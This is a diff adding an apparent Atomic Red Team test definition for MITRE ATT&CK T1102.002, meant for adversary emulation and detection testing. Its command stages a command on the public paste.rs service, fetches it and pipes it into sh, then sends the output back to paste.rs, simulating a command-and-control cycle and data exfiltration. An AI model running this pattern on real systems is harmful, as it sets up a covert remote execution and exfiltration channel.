@@ -1,0 +1,13 @@
+{
+  "ID": "T1102.002",
+  "Title": "Web Service: Bidirectional Communication",
+  "Description": "This technique covers adversaries using a legitimate, third-party web service as a bidirectional command and control channel to send commands to a compromised host and retrieve results, blending malicious traffic with normal web service usage.",
+  "atomic_tests": [
+    {
+      "title": "Bidirectional C2 Simulation via paste.rs (sh)",
+      "auto_generated_guid": "ec9ab81c-8053-4957-8c66-0218381ab564",
+      "description": "Stages a command on paste.rs, fetches and executes it locally, then exfiltrates the execution output back to paste.rs to simulate a full bidirectional C2 cycle over a public web service.",
+      "command": "STAGE_URL=$(curl -s -X POST -d \"#{safe_command}\" \"#{paste_service}\")\necho \"Command staged at: $STAGE_URL\"\nOUTPUT=$(curl -s \"$STAGE_URL\" | sh 2>&1)\necho \"Fetched and executed command. Output: $OUTPUT\"\nEXFIL_URL=$(echo \"$OUTPUT\" | curl -s -X POST --data-binary @- \"#{paste_service}\")\necho \"Results exfiltrated to: $EXFIL_URL\"\necho \"--- Attacker sees ---\"\ncurl -s \"$EXFIL_URL\"\n"
+    }
+  ]
+}
